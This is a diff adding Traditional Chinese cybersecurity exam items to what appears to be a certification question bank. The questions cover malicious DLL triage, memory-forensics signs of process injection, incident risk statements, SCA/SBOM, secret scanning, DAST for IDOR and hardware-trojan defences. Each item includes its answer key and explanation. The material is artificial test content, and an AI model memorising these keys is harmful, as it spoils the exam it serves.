+    {
+      "id": "q_intermediate_115-2_p_34",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "【題組 4】依題組情境，關於 update.dat 的初步分析，下列哪一項判斷最適當？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "update.dat 的副檔名不是 .dll，所以即使 PE Header 顯示為 DLL，也不應視為可執行元件"
+        },
+        {
+          "id": "opt_b",
+          "text": "update.dat 含有 Mozilla/5.0 與 POST /api/v2/checkin，因此只能判斷它與網頁瀏覽有關"
+        },
+        {
+          "id": "opt_c",
+          "text": "update.dat 位於使用者暫存目錄，因此一定是瀏覽器或 Office 自動產生的暫存檔"
+        },
+        {
+          "id": "opt_d",
+          "text": "update.dat 雖以 .dat 命名，但檔案型態為 PE DLL，且同時出現程序注入、反除錯、持久化與網路通訊相關字串"
+        }
+      ],
+      "correctAnswers": [
+        "opt_d"
+      ],
+      "explanation": "檔案型態應以 PE Header 與內容字串判定而非副檔名；同時具備注入、反除錯、持久化與通訊特徵，應視為惡意 DLL。",
+      "year": "115-2",
+      "category": "資訊安全防護實務",
+      "questionGroupId": "4"
+    },
+    {
+      "id": "q_intermediate_115-2_p_35",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "【題組 4】依題組情境，若調查人員要確認是否存在程序注入或記憶體中惡意程式碼執行跡象，下列哪一項證據最直接支持此判斷？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "Event ID 7045 顯示建立了 WinUpdateSvc 服務，因此可直接證明 regsvr32.exe 被注入"
+        },
+        {
+          "id": "opt_b",
+          "text": "netscan 顯示 regsvr32.exe 對外部 IP 建立 TCP/443 連線，代表發生程序注入"
+        },
+        {
+          "id": "opt_c",
+          "text": "pslist 顯示 WINWORD.EXE、powershell.exe、rundll32.exe 與 regsvr32.exe 的父子程序關係"
+        },
+        {
+          "id": "opt_d",
+          "text": "malfind 顯示 rundll32.exe 與 regsvr32.exe 存在 PAGE_EXECUTE_READWRITE 的記憶體區段"
+        }
+      ],
+      "correctAnswers": [
+        "opt_d"
+      ],
+      "explanation": "可讀寫且可執行的 RWX 記憶體區段是注入程式碼在記憶體中執行的直接跡象；服務建立、對外連線與父子關係都只能間接佐證。",
+      "year": "115-2",
+      "category": "資訊安全防護實務",
+      "questionGroupId": "4"
+    },
+    {
+      "id": "q_intermediate_115-2_p_36",
+      "questionBank": "intermediate",
+      "type": "multiple",
+      "question": "【題組 4】依題組情境，綜合題組情境資訊，若要撰寫資安健診報告中的「主要風險敘述」，下列哪些最「不」恰當？（複選）",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "該事件應判定為正常 Office 文件開啟流程，因為起點是 explorer.exe 與 WINWORD.EXE，兩者皆為合法 Windows 與 Office 程序"
+        },
+        {
+          "id": "opt_b",
+          "text": "該主機疑似遭惡意文件觸發腳本執行，後續使用 PowerShell、rundll32.exe 與 regsvr32.exe 等合法系統工具執行可疑活動"
+        },
+        {
+          "id": "opt_c",
+          "text": "該事件的主要風險僅限於外部 HTTPS 連線，若封鎖 cdn-update-check[.]com 後，即可判定主機已完全恢復安全"
+        },
+        {
+          "id": "opt_d",
+          "text": "該事件應優先歸類為 Windows Update 異常，因為服務名稱為 WinUpdateSvc，且連線使用 TCP/443，符合一般更新流量特徵"
+        }
+      ],
+      "correctAnswers": [
+        "opt_a",
+        "opt_c",
+        "opt_d"
+      ],
+      "explanation": "合法程序被濫用（Living-off-the-Land）不代表事件正常，封鎖單一網域也不能判定主機已安全，偽裝成更新服務名稱更不可據以歸類為更新異常。",
+      "year": "115-2",
+      "category": "資訊安全防護實務",
+      "questionGroupId": "4"
+    },
+    {
+      "id": "q_intermediate_115-2_p_37",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "【題組 5】承題組情境，團隊需盤點專案的開源相依套件、比對已知漏洞並產出可追溯清單。下列哪一項安全測試元件最為適切？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "DAST 動態應用程式安全測試，於執行期間追蹤並盤點相依套件的異常行為"
+        },
+        {
+          "id": "opt_b",
+          "text": "軟體供應鏈黑箱滲透測試，模擬攻擊探測以羅列第三方元件的已知漏洞"
+        },
+        {
+          "id": "opt_c",
+          "text": "SCA 軟體組成分析，並產出 SBOM（軟體物料清單）"
+        },
+        {
+          "id": "opt_d",
+          "text": "SAST 靜態應用程式安全測試，掃描專案原始碼以建立開源套件弱點清單"
+        }
+      ],
+      "correctAnswers": [
+        "opt_c"
+      ],
+      "explanation": "盤點相依元件、比對已知漏洞並產出可追溯清單是 SCA 與 SBOM 的職責；SAST 看自家程式碼缺陷，DAST 看執行期行為。（答案經官方公告答案表核對一致）",
+      "year": "115-2",
+      "category": "資訊安全防護實務",
+      "questionGroupId": "5"
+    },
+    {
+      "id": "q_intermediate_115-2_p_38",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "【題組 5】依題組情境，針對「晶圓代工廠 API 金鑰與 GDSII 簽章憑證被硬編碼（hard coded）於版控庫」的問題，依「左移（shift-left）」原則，下列哪一種整合方式最能在問題擴散前預先攔截？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "等正式環境部署後，以 DAST 對執行中的服務進行掃描"
+        },
+        {
+          "id": "opt_b",
+          "text": "維持每季一次的人工程式碼審查，由資深工程師逐行檢視"
+        },
+        {
+          "id": "opt_c",
+          "text": "待滲透測試報告交付後，再依建議逐項修補"
+        },
+        {
+          "id": "opt_d",
+          "text": "將祕密掃描（Secret Scanning）整合至 pre-commit hook 與 CI 階段，並設為品質關卡（quality gate），阻擋含金鑰的提交進入版控"
+        }
+      ],
+      "correctAnswers": [
+        "opt_d"
+      ],
+      "explanation": "左移原則要求在提交當下以 Secret Scanning 品質關卡阻擋金鑰進入版控，部署後或季審查都太晚。",
+      "year": "115-2",
+      "category": "資訊安全防護實務",
+      "questionGroupId": "5"
+    },
+    {
+      "id": "q_intermediate_115-2_p_39",
+      "questionBank": "intermediate",
+      "type": "single",
+      "question": "【題組 5】依題組情境，跨國設計協作入口網站的 REST API 存在「驗證繞過／越權存取（IDOR）」弱點，此弱點僅在應用程式「執行期」才會顯現，靜態原始碼掃描並未發現。下列哪一種測試方式最適合用來偵測並驗證這類執行期弱點？",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "產出完整的 SBOM 軟體物料清單，全面盤點系統架構與第三方 API 模組的存取風險"
+        },
+        {
+          "id": "opt_b",
+          "text": "DAST / API 安全測試，並以滲透測試實際驗證可利用性"
+        },
+        {
+          "id": "opt_c",
+          "text": "執行 SCA 軟體組成分析，比對最新漏洞庫以揪出 API 框架中潛藏的已知驗證缺失"
+        },
+        {
+          "id": "opt_d",
+          "text": "整合進階 SAST 靜態程式碼掃描，透過深度資料流分析找出 API 的越權驗證漏洞"
+        }
+      ],
+      "correctAnswers": [
+        "opt_b"
+      ],
+      "explanation": "僅在執行期成立的越權弱點須以 DAST/API 安全測試實際發送請求驗證，SBOM、SCA 與 SAST 都無法證明可利用性。",
+      "year": "115-2",
+      "category": "資訊安全防護實務",
+      "questionGroupId": "5"
+    },
+    {
+      "id": "q_intermediate_115-2_p_40",
+      "questionBank": "intermediate",
+      "type": "multiple",
+      "question": "【題組 5】依題組情境，針對「以 AI 生成、植入於 RTL 階段、潛伏觸發的硬體木馬」這類 2026 年新型態複合威脅，下列哪些是「正確且互補」的縱深防禦與安全測試元件整合作法？（複選）",
+      "options": [
+        {
+          "id": "opt_a",
+          "text": "既有的軟體 SAST 工具可涵蓋 HDL / RTL 層級的硬體木馬偵測"
+        },
+        {
+          "id": "opt_b",
+          "text": "對第三方設計工具鏈導入 SBOM 與供應商資安評估機制（如 SEMI 的 SSCA），建立來源可信度與可追溯性"
+        },
+        {
+          "id": "opt_c",
+          "text": "導入專屬的硬體木馬 / RTL 安全驗證（形式化驗證、未使用邏輯與可疑觸發條件偵測、功能與覆蓋率分析），補足軟體源碼掃描無法涵蓋的層面"
+        },
+        {
+          "id": "opt_d",
+          "text": "在防火牆阻擋已知惡意 IP，可防止已植入晶片內的潛伏型木馬被觸發"
+        }
+      ],
+      "correctAnswers": [
+        "opt_b",
+        "opt_c"
+      ],
+      "explanation": "RTL 硬體木馬須靠專屬硬體驗證加工具鏈 SBOM/供應商評估；軟體 SAST 看不到 HDL 層級，防火牆也擋不住晶片內潛伏觸發。",
+      "year": "115-2",
+      "category": "資訊安全防護實務",
+      "questionGroupId": "5"
+    }
+  ]
+}
